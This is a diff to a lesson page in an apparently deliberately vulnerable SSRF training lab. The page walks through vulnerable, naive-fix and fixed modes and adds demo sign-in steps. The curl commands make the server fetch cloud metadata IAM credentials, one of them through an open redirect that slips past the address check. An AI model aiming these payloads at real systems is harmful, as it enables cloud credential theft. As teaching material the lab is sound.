@@ -10,6 +10,25 @@ order: 60
 cwe: CWE-918
 severity: 4
 severity_reason: Reaches internal services past the address check, through a redirect
+guide-1-field: customer
+guide-2-field: secret
+guide-2-submit: default
+guide-3-field: link
+guide-3-submit: default
+guide-6-field: customer
+guide-7-field: secret
+guide-7-submit: default
+guide-8-field: link
+guide-8-submit: default
+guide-9-field: link
+guide-9-submit: default
+guide-13-field: customer
+guide-14-field: secret
+guide-14-submit: default
+guide-15-field: link
+guide-15-submit: default
+guide-16-field: link
+guide-16-submit: default
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-redirect
 ---
@@ -63,7 +82,20 @@ curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' 
 curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-redirect/vulnerable/messages -d message=Hi --data-urlencode link=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
 ```
 
-**2. Naive fix.** Switch to *Naive fix* (press `2`). The worker now resolves the host name and refuses
+**2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
+sign-in. Her username:
+
+```victim
+anna.berg
+```
+
+and her password:
+
+```victim
+midsommar-pole-7
+```
+
+The worker now resolves the host name and refuses
 private, loopback and link-local addresses. Paste the same link:
 
 ```victim
@@ -94,7 +126,20 @@ curl -s -b ~/naive.jar http://portal:3000/v/ssrf-redirect/naive/messages -d mess
 curl -s -b ~/naive.jar http://portal:3000/v/ssrf-redirect/naive/messages -d message=Hi --data-urlencode link='http://www.fjallgear.example/out?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker' | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
 ```
 
-**3. Fixed.** Switch to *Fixed* (press `3`). Pasted directly, the metadata address gets the allowlist's
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
+sign-in. Her username:
+
+```victim
+anna.berg
+```
+
+and her password:
+
+```victim
+midsommar-pole-7
+```
+
+Pasted directly, the metadata address gets the allowlist's
 answer, before any request ("We show previews for links to www.fjallgear.example and
 www.ledgerly.example."). Now the redirector link that worked on Naive:
 
